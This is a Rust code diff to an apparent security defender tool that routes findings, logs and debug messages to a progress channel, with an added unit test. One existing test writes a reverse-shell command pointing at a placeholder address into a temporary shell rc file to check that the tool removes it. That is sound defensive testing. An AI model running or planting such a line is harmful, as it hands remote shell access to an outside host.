@@ -400,9 +400,19 @@ impl DefenderContext {
     }
 
     /// Send a structured finding to the TUI, or print it in legacy mode.
+    ///
+    /// Without a findings channel but with a progress channel (the TUI's
+    /// Backups, Restore and Router workers) the finding goes to the progress
+    /// pane: printing there would scribble over the alternate screen.
     pub fn emit(&self, finding: Finding) {
         if let Some(tx) = &self.finding_tx {
             let _ = tx.send(finding);
+        } else if let Some(tx) = &self.progress_tx {
+            let _ = tx.send(format!(
+                "[{}] {}",
+                finding.severity.label(),
+                finding.summary
+            ));
         } else {
             println!("[{}] {}", finding.severity.label(), finding.summary);
         }
@@ -418,6 +428,8 @@ impl DefenderContext {
     pub fn log_msg(&self, msg: &str) {
         if self.in_tui() {
             self.emit(Finding::new(Severity::Info, "log", msg, ""));
+        } else if let Some(tx) = &self.progress_tx {
+            let _ = tx.send(msg.to_string());
         } else {
             println!("{}", msg);
         }
@@ -432,7 +444,12 @@ impl DefenderContext {
 
     /// Print only when running with `--verbose`.
     pub fn debug(&self, message: &str) {
-        if self.verbose {
+        if !self.verbose {
+            return;
+        }
+        if let Some(tx) = &self.progress_tx {
+            let _ = tx.send(format!("[debug] {}", message));
+        } else if self.finding_tx.is_none() {
             println!("[debug] {}", message);
         }
     }
@@ -968,6 +985,17 @@ mod tests {
         std::fs::write(&rc, "export A=1\nbash -i >& /dev/tcp/1.2.3.4/9 0>&1\n").unwrap();
         assert!(ctx.remove_line_from_file_logged(&rc, "bash -i >& /dev/tcp/1.2.3.4/9 0>&1"));
         assert_eq!(std::fs::read_to_string(&rc).unwrap(), "export A=1\n");
+    }
+
+    #[test]
+    fn progress_only_context_never_prints() {
+        let (tx, rx) = std::sync::mpsc::channel();
+        let ctx = DefenderContext::new(PathBuf::from("/dev/null"), true).with_progress(tx);
+        ctx.log_msg("hello");
+        ctx.emit(Finding::new(Severity::High, "t", "boom", ""));
+        ctx.debug("dbg");
+        let got: Vec<String> = rx.try_iter().collect();
+        assert_eq!(got, vec!["hello", "[HIGH] boom", "[debug] dbg"]);
     }
 
     #[test]
